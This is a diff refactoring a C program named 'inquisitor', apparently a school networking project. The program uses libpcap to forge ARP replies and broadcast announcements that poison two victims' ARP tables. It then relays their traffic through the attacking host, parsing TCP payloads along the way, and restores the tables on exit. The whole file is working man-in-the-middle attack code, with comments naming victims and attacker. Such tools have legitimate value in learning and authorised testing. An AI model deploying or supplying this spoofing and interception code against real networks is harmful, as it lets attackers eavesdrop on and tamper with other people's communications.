@@ -1,6 +1,7 @@
 #include <pcap/pcap.h>
 #include <unistd.h>
 #include <stdio.h>
+#include <stdint.h>
 #include <arpa/inet.h>
 #include <net/ethernet.h>
 #include <netinet/ip.h>
@@ -9,6 +10,7 @@
 #include <signal.h>
 #include <sys/ioctl.h>
 #include <net/if.h>
+#include <net/if_arp.h>
 #include <sys/socket.h>
 #include <netinet/ether.h> // only in linux
 #include <stdbool.h>
@@ -17,28 +19,23 @@ static pcap_t *g_handle = NULL;
 volatile sig_atomic_t	g_signal = 0;
 static bool g_verbose = false;
 
-#define ETHERNET_HEADER 14
-#define MIN_IP_HEADER 20
-#define MIN_TCP_HEADER 20
+#define IP_ADDR_LEN sizeof(struct in_addr)   // 4
+#define MIN_IP_HEADER sizeof(struct ip)      // 20
+#define MIN_TCP_HEADER sizeof(struct tcphdr) // 20
+#define ARP_PACKET_LEN (ETHER_HDR_LEN + sizeof(struct ether_arp)) // 14 + 28 = 42
 #define LINUX_INTERFACE_NAME "eth0"
+#define CAPTURE_TIMEOUT_MS 1000
 
-typedef struct fwd_ctx{
+typedef struct fwd_ctx {
     pcap_t *handle;
-    u_char inq_mac[6];
-    u_char src_mac[6];
-    u_char targ_mac[6];
-    u_char src_ip[4];
-    u_char targ_ip[4];
+    u_char inq_mac[ETHER_ADDR_LEN];
+    u_char src_mac[ETHER_ADDR_LEN];
+    u_char targ_mac[ETHER_ADDR_LEN];
+    u_char src_ip[IP_ADDR_LEN];
+    u_char targ_ip[IP_ADDR_LEN];
 } t_fwd_ctx;
 
-static void put16(u_char *p, uint16_t data){
-    // big endian, for 0x0800
-    p[0] = (u_char)(data >> 8); // high-byte 08
-    p[1] = (u_char)data; // low-byte 00
-}
-
-void	sigint_handler(int sig)
-{
+void	sigint_handler(int sig) {
     g_signal = sig;
     pcap_breakloop(g_handle);
 }
@@ -52,109 +49,91 @@ int	set_signal_handler() {
 	return (sigaction(SIGINT, &sa, NULL));
 }
 
-void send_arp_announcement(const u_char claimed_mac[6], const u_char claimed_ip[4]){
-    u_char packet[42] = {0};
-    char bcast[6] = {0xff, 0xff,0xff,0xff,0xff,0xff};
+void send_arp_reply(const u_char dst_mac[ETHER_ADDR_LEN],
+    const u_char src_mac[ETHER_ADDR_LEN],
+    const u_char sender_ip[IP_ADDR_LEN],
+    const u_char target_ip[IP_ADDR_LEN]) {
+    u_char packet[ARP_PACKET_LEN] = {0};
+    struct ether_header *eh= (struct ether_header *)packet;
+    struct ether_arp *arp= (struct ether_arp *)(packet + ETHER_HDR_LEN);
 
-    memcpy(packet, bcast, 6);
-    memcpy(packet + 6, claimed_mac, 6); // ethernet source MAC (attacker)
-    put16(packet + 12, ETHERTYPE_ARP);  // ARP
+    memcpy(eh->ether_dhost, dst_mac, ETHER_ADDR_LEN); // ethernet destination MAC (victim A)
+    memcpy(eh->ether_shost, src_mac, ETHER_ADDR_LEN); // ethernet source MAC (inq_mac)
+    eh->ether_type = htons(ETHERTYPE_ARP);            // ether type: ARP
 
-    put16(packet + 14, 1); // Ethernet (1) TODO find number actual
-    put16(packet + 16, ETHERTYPE_IP); // IPV4
-    packet[18] = 6; // MAC length
-    packet[19] = 4; // IP length
-    put16(packet + 20, 2); // ARP reply (2)
-    memcpy(packet + 22, claimed_mac, 6); // MAC claimed in ARP
-    memcpy(packet + 28, claimed_ip, 4); // IP claimed in ARP
-    memcpy(packet + 32, bcast, 6); // target mac
-    memcpy(packet + 38, claimed_ip, 4); // target ip
+    arp->ea_hdr.ar_hrd = htons(ARPHRD_ETHER);         // Ethernet (1)
+    arp->ea_hdr.ar_pro = htons(ETHERTYPE_IP);         // ether type: IPV4
+    arp->ea_hdr.ar_hln = ETHER_ADDR_LEN;              // MAC length
+    arp->ea_hdr.ar_pln = IP_ADDR_LEN;                 // IP length
+    arp->ea_hdr.ar_op = htons(ARPOP_REPLY);           // ARP reply (2)
+
+    memcpy(arp->arp_sha, src_mac, ETHER_ADDR_LEN);    // ARP source hardware address (MAC claimed in ARP: inq_mac)
+    memcpy(arp->arp_spa, sender_ip, IP_ADDR_LEN);     // ARP source protocol address (IP claimed in ARP: victim B's IP)
+    memcpy(arp->arp_tha, dst_mac, ETHER_ADDR_LEN);    // ARP target hardware address
+    memcpy(arp->arp_tpa, target_ip, IP_ADDR_LEN);     // ARP target protocol address (victim A's IP)
 
     if (pcap_sendpacket(g_handle, packet, sizeof(packet))) // returns 0 on success
         fprintf(stderr, "Couldn't send arp packet: %s\n", pcap_geterr(g_handle));
 }
 
-void send_arp_reply(
-    const u_char dst_mac[6],
-    const u_char src_mac[6],
-    const u_char sender_ip[4],
-    const u_char target_ip[4]){
-    u_char packet[42] = {0};
-
-    memcpy(packet, dst_mac, 6);         // ethernet destination MAC (victim)
-    memcpy(packet + 6, src_mac, 6); // ethernet source MAC (attacker)
-    put16(packet + 12, ETHERTYPE_ARP);  // ARP
-
-    put16(packet + 14, 1); // Ethernet (1) TODO find number actual
-    put16(packet + 16, ETHERTYPE_IP); // IPV4
-    packet[18] = 6; // MAC length
-    packet[19] = 4; // IP length
-    put16(packet + 20, 2); // ARP reply (2)
-    memcpy(packet + 22, src_mac, 6); // MAC claimed in ARP (ARP source MAC)
-    memcpy(packet + 28, sender_ip, 4); // IP claimed in ARP (ARC source IP)
-    memcpy(packet + 32, dst_mac, 6);
-    memcpy(packet + 38, target_ip, 4); // victim IP
-
-    if (pcap_sendpacket(g_handle, packet, sizeof(packet))) // returns 0 on success
-        fprintf(stderr, "Couldn't send arp packet: %s\n", pcap_geterr(g_handle));
+void send_arp_announcement(const u_char claimed_mac[ETHER_ADDR_LEN], const u_char claimed_ip[IP_ADDR_LEN]) {
+    u_char bcast[ETHER_ADDR_LEN];
+    memset(&bcast, 0xff, sizeof(bcast));
+    send_arp_reply(bcast, claimed_mac, claimed_ip, claimed_ip);
 }
 
 /*
-    poison both directions
+    Poison both directions
+
+    NOTE: `send_arp_announcement()` was not really required for poisoning but was
+    required for restoring.
 */
-void poison_arp_table(
-    const u_char inq_mac[6],
-    const u_char src_ip[4],
-    const u_char src_mac[6],
-    const u_char targ_ip[4],
-    const u_char targ_mac[6]) {
+void poison_arp_table(const t_fwd_ctx *ctx) {
     printf("  Poisoning ARP tables...\n");
-    send_arp_reply(src_mac, inq_mac, targ_ip, src_ip);
-    // send_arp_announcement(inq_mac, targ_ip);
-    send_arp_reply(targ_mac, inq_mac, src_ip, targ_ip);
-    // send_arp_announcement(inq_mac, src_ip);
+    send_arp_reply(ctx->src_mac, ctx->inq_mac, ctx->targ_ip, ctx->src_ip);
+    send_arp_announcement(ctx->inq_mac, ctx->targ_ip);
+    send_arp_reply(ctx->targ_mac, ctx->inq_mac, ctx->src_ip, ctx->targ_ip);
+    send_arp_announcement(ctx->inq_mac, ctx->src_ip);
 }
 
 /*
-    restore poisoned arp tables both directions
+    Restore poisoned arp tables both directions
+
+    NOTE: `send_arp_announcement()` was not really required for poisoning but was
+    required for restoring -> DO NOT remove it. Without it restoring was done only
+    on one device.
 */
-void restore_arp_table(
-    const u_char inq_mac[6],
-    const u_char src_ip[4],
-    const u_char src_mac[6],
-    const u_char targ_ip[4],
-    const u_char targ_mac[6]) {
-    (void)inq_mac;
+void restore_arp_table(const t_fwd_ctx *ctx) {
     printf("  Restoring ARP tables...\n");
-    send_arp_reply(src_mac, targ_mac, targ_ip, src_ip);
-    send_arp_announcement(targ_mac, targ_ip);
-    send_arp_reply(targ_mac, src_mac, src_ip, targ_ip);
-    send_arp_announcement(src_mac, src_ip);
+    send_arp_reply(ctx->src_mac, ctx->targ_mac, ctx->targ_ip, ctx->src_ip);
+    send_arp_announcement(ctx->targ_mac, ctx->targ_ip);
+    send_arp_reply(ctx->targ_mac, ctx->src_mac, ctx->src_ip, ctx->targ_ip);
+    send_arp_announcement(ctx->src_mac, ctx->src_ip);
 }
 
 void got_packet(u_char *user, const struct pcap_pkthdr *h, const u_char *bytes){
     t_fwd_ctx *ctx = (t_fwd_ctx *)user;
-    if (h->caplen < ETHERNET_HEADER + 20)
+    if (h->caplen < ETHER_HDR_LEN + MIN_IP_HEADER)
         return ;
 
     /* The Ethernet header */
     const struct ether_header *ethernet = (const struct ether_header *)(bytes);
 
     // Check if dest is `inquisitor` and source is either of the victims
-    u_char new_dst[6];
-    if (memcmp(ethernet->ether_dhost, ctx->inq_mac, 6)) // check if dest is inquisitor
+    u_char new_dst[ETHER_ADDR_LEN];
+    if (memcmp(ethernet->ether_dhost, ctx->inq_mac, ETHER_ADDR_LEN))
         return ;
-    if (!memcmp(ethernet->ether_shost, ctx->src_mac, 6))
-        memcpy(new_dst, ctx->targ_mac, 6);
-    else if (!memcmp(ethernet->ether_shost, ctx->targ_mac, 6))
-        memcpy(new_dst, ctx->src_mac, 6);
+    if (!memcmp(ethernet->ether_shost, ctx->src_mac, ETHER_ADDR_LEN))
+        memcpy(new_dst, ctx->targ_mac, ETHER_ADDR_LEN);
+    else if (!memcmp(ethernet->ether_shost, ctx->targ_mac, ETHER_ADDR_LEN))
+        memcpy(new_dst, ctx->src_mac, ETHER_ADDR_LEN);
     else
         return;
-    // forward packet to the correct dest
+    // Forward packet to the correct dest
     u_char fwd[h->caplen];
     memcpy(fwd, bytes, h->caplen); // copy all bytes
-    memcpy(fwd, new_dst, 6); // rewrite destination MAC
-    memcpy(fwd + 6, ctx->inq_mac, 6); // rewrite source MAC
+    memcpy(fwd, new_dst, ETHER_ADDR_LEN); // rewrite destination MAC
+    memcpy(fwd + ETHER_ADDR_LEN, ctx->inq_mac, ETHER_ADDR_LEN); // rewrite source MAC
     if (pcap_sendpacket(ctx->handle, fwd, h->caplen))  // returns 0 on success
         fprintf(stderr, "Couldn't forward packet: %s\n", pcap_geterr(ctx->handle));
 
@@ -166,9 +145,9 @@ void got_packet(u_char *user, const struct pcap_pkthdr *h, const u_char *bytes){
         return ;
     }
     /* The IP header */
-    const struct ip *ip = (const struct ip *)(bytes + ETHERNET_HEADER);
-    size_t ip_hlen = (size_t)ip->ip_hl * 4;
-    if (ip_hlen < MIN_IP_HEADER || h->caplen < ETHERNET_HEADER + ip_hlen) {
+    const struct ip *ip = (const struct ip *)(bytes + ETHER_HDR_LEN);
+    size_t ip_hlen = (size_t)ip->ip_hl * sizeof(uint32_t); // hl * 4
+    if (ip_hlen < MIN_IP_HEADER || h->caplen < ETHER_HDR_LEN + ip_hlen) {
         printf("   * Invalid IP header length: %zu bytes\n", ip_hlen);
         return;
     }
@@ -176,18 +155,18 @@ void got_packet(u_char *user, const struct pcap_pkthdr *h, const u_char *bytes){
         printf("   * Invalid IP protocol: %i\n", ip->ip_p);
         return;
     }
-    if (h->caplen < ETHERNET_HEADER + ip_hlen + MIN_TCP_HEADER) {
+    if (h->caplen < ETHER_HDR_LEN + ip_hlen + MIN_TCP_HEADER) {
         printf("   * Truncated TCP header\n");
         return;
     }
     /* The TCP header */
-    const struct tcphdr *tcp = (const struct tcphdr*)(bytes + ETHERNET_HEADER + ip_hlen);
-    size_t tcp_hlen = (size_t)tcp->th_off * 4;
-    if (tcp_hlen < MIN_TCP_HEADER || h->caplen < ETHERNET_HEADER + ip_hlen + tcp_hlen) {
+    const struct tcphdr *tcp = (const struct tcphdr*)(bytes + ETHER_HDR_LEN + ip_hlen);
+    size_t tcp_hlen = (size_t)tcp->th_off * sizeof(uint32_t); // th_off * 4
+    if (tcp_hlen < MIN_TCP_HEADER || h->caplen < ETHER_HDR_LEN + ip_hlen + tcp_hlen) {
         printf("   * Invalid TCP header length: %zu bytes\n", tcp_hlen);
         return;
     }
-    size_t payload_off = ETHERNET_HEADER + ip_hlen + tcp_hlen;
+    size_t payload_off = ETHER_HDR_LEN + ip_hlen + tcp_hlen;
     /* Packet payload */
     const char *payload = (const char *)(bytes + payload_off);
     size_t payload_len = h->caplen - payload_off;
@@ -206,7 +185,7 @@ pcap_t *open_session(){
 
     // Open the session
     pcap_t *handle; // Session handle
-    handle = pcap_open_live(LINUX_INTERFACE_NAME, BUFSIZ, 1, 1000, errbuf);
+    handle = pcap_open_live(LINUX_INTERFACE_NAME, BUFSIZ, 1, CAPTURE_TIMEOUT_MS, errbuf);
     if (handle == NULL){
         fprintf(stderr, "Couldn't open device %s: %s\n", LINUX_INTERFACE_NAME, errbuf);
         return NULL;
@@ -224,8 +203,8 @@ pcap_t *open_session(){
     // Apply the filter
     if (pcap_setfilter(handle, &fp) == -1){
         fprintf(stderr, "Couldn't install filter %s: %s\n", filter_exp, pcap_geterr(handle));
-        pcap_close(handle);
         pcap_freecode(&fp);
+        pcap_close(handle);
         return NULL;
     }
     pcap_freecode(&fp);
@@ -238,87 +217,71 @@ pcap_t *open_session(){
 
     REF: https://stackoverflow.com/questions/1779715/how-to-get-mac-address-of-your-machine-using-a-c-program
 */
-int get_mac_address(u_char mac[6]){
+int get_mac_address(u_char mac[ETHER_ADDR_LEN]){
     struct ifreq ifr;
-    int success = -1;
 
     int sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_IP);
-    if (sock == -1) {
+    if (sock == -1)
         return -1;
-    }
     memset(&ifr, 0, sizeof(ifr));
     strcpy(ifr.ifr_name, LINUX_INTERFACE_NAME);
-    if (ioctl(sock, SIOCGIFFLAGS, &ifr) == -1) {
+    if (ioctl(sock, SIOCGIFHWADDR, &ifr) == -1) {
         close(sock);
         return -1;
     }
-    if (ioctl(sock, SIOCGIFHWADDR, &ifr) == 0) {
-        success = 0;
-        memcpy(mac, ifr.ifr_hwaddr.sa_data, 6);
-    }
+    memcpy(mac, ifr.ifr_hwaddr.sa_data, ETHER_ADDR_LEN);
     close(sock);
-    return success;
+    return 0;
 }
 
-void build_context(t_fwd_ctx *ctx, const u_char *inq_mac, const u_char *src_mac, const u_char *targ_mac, const u_char *src_ip, const u_char *targ_ip){
-    ctx->handle = g_handle;
-    memcpy(ctx->inq_mac, inq_mac, 6);
-    memcpy(ctx->src_mac, src_mac, 6);
-    memcpy(ctx->targ_mac, targ_mac, 6);
-    memcpy(ctx->src_ip, src_ip, 4);
-    memcpy(ctx->targ_ip, targ_ip, 4);
+/*
+    Convert IP from presentaion to numeric, and mac address from ASCII to network.
+
+    NOTE: ether_aton returns pointer to static buffer overwritten by next call,
+    so it needs to be saved tmp and copied
+*/
+int ether_inet_aton(const char *ip, u_char *ip_out, const char *mac, u_char *mac_out){
+    if (inet_pton(AF_INET, ip, ip_out) != 1){
+        printf("Error: invalid IP address: %s\n", ip);
+        return -1;
+    }
+    struct ether_addr *tmp = ether_aton(mac);
+    if (!tmp){
+        printf("Error: invalid MAC address: %s\n", mac);
+        return -1;
+    }
+    memcpy(mac_out, tmp->ether_addr_octet, ETHER_ADDR_LEN);
+    return 0;
 }
 
 int main(int ac, char **av){
-    if ((ac != 5 && ac != 6) || (ac == 6 && strcmp(av[5], "-v"))){
-        printf("usage: inquisitor ip_src mac_src ip_targ mac_targ [-v]\n");
+    if ((ac != 5 && ac != 6) || (ac == 6 && strcmp(av[1], "-v"))){
+        printf("usage: inquisitor [-v] ip_src mac_src ip_targ mac_targ\n");
         return 1;
     }
-    if (ac == 6)
+    if (ac == 6){
         g_verbose = true;
-    struct ether_addr *tmp = ether_aton(av[2]);
-    // ether_aton returns pointer to tatic buffer overwritten by next call,
-    // so it needs to be saved tmp and copied
-    if (!tmp){
-        printf("Error: invalid MAC address\n");
-            return 1;
+        av++;
     }
-    struct ether_addr mac_src;
-    struct ether_addr mac_targ;
-    memcpy(&mac_src, tmp, sizeof(mac_src));
-    tmp =  ether_aton(av[4]);
-    if (!tmp){
-        printf("Error: invalid MAC address\n");
-            return 1;
-    }
-    memcpy(&mac_targ, tmp, sizeof(mac_targ));
-    struct in_addr ip_src, ip_targ;
-    if (inet_pton(AF_INET, av[1], &ip_src) != 1
-        || inet_pton(AF_INET, av[3], &ip_targ) != 1){
-            printf("Error: invalid IP address\n");
-            return 1;
-    }
-    const u_char *src_ip = (const u_char *)&ip_src.s_addr;
-    const u_char *targ_ip = (const u_char *)&ip_targ.s_addr;
-    const u_char *src_mac = mac_src.ether_addr_octet;
-    const u_char *targ_mac = mac_targ.ether_addr_octet;
-    u_char inq_mac[6];
-    if (get_mac_address(inq_mac) == -1)
+    t_fwd_ctx ctx = {0};
+    if (ether_inet_aton(av[1], ctx.src_ip, av[2], ctx.src_mac) != 0
+        || ether_inet_aton(av[3], ctx.targ_ip, av[4], ctx.targ_mac) != 0)
+        return 1;
+    if (get_mac_address(ctx.inq_mac) == -1)
         return 1;
     g_handle = open_session();
     if (!g_handle)
         return 1;
+    ctx.handle = g_handle;
     if (set_signal_handler() == -1){
         perror("Error setting up signal");
         pcap_close(g_handle);
         return 1;
     }
-    t_fwd_ctx ctx;
-    build_context(&ctx, inq_mac, src_mac, targ_mac, src_ip, targ_ip);
-    poison_arp_table(inq_mac, src_ip, src_mac, targ_ip, targ_mac);
+    poison_arp_table(&ctx);
     // Grab packets in a loop
     pcap_loop(g_handle, -1, got_packet, (u_char *)&ctx);
     // if g_signal then restore ?
-    restore_arp_table(inq_mac, src_ip, src_mac, targ_ip, targ_mac);
+    restore_arp_table(&ctx);
     pcap_close(g_handle); // close session
 }
